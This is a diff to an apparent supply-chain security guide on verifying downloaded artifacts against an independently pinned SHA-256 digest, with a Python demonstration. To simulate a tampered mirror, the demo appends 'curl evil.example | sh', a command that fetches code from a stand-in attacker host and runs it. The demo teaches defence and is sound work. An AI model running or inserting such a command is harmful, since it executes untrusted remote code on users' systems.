@@ -87,8 +87,11 @@ source (reviewed, protected branch)
   -> deploy gate verifies signature, identity and provenance before running
 ```
 
-Verify a downloaded artifact against a pinned digest before using it. This is
-what `--require-hashes` and image digests (`image@sha256:...`) do for you:
+Verify a downloaded artifact against a digest obtained independently from
+a trusted release manifest or reviewed configuration. **Never calculate the
+expected digest from the untrusted download itself**: that would approve a
+tampered download. This is the trust boundary enforced by `--require-hashes`
+and image digests (`image@sha256:...`):
 
 ```python
 import hashlib
@@ -104,21 +107,23 @@ def verify_sha256(path: Path, expected_hex: str) -> None:
     with path.open("rb") as f:
         for chunk in iter(lambda: f.read(1 << 16), b""):
             h.update(chunk)
-    # compare_digest avoids leaking how many leading characters matched
+    # Check the observed digest against the independently trusted digest
     if not hmac.compare_digest(h.hexdigest(), expected_hex.lower()):
         raise IntegrityError(f"{path.name}: sha256 mismatch, refusing to use it")
 
-payload = b"#!/bin/sh\necho installing tool v1.4.2\n"
-PINNED = hashlib.sha256(payload).hexdigest()     # recorded when the release was reviewed
+# This digest was pinned independently at release review, not computed
+# from the downloaded file. In a real workflow, store it in trusted config.
+REVIEWED_SHA256 = "430da46d8752e0b90743ebb82701517bb4bc49793e93eb8aa3f6983e6a9cd2f3"
+payload = b"#!/bin/sh\necho installing tool v1.4.2\n"  # simulated download
 
 with tempfile.TemporaryDirectory() as tmp:
     artifact = Path(tmp) / "install.sh"
     artifact.write_bytes(payload)
-    verify_sha256(artifact, PINNED)              # passes: bytes match the pin
+    verify_sha256(artifact, REVIEWED_SHA256)              # passes: bytes match the pin
 
     artifact.write_bytes(payload + b"curl evil.example | sh\n")   # tampered mirror
     try:
-        verify_sha256(artifact, PINNED)
+        verify_sha256(artifact, REVIEWED_SHA256)
         raise AssertionError("tampered artifact was accepted")
     except IntegrityError as e:
         print("rejected:", e)
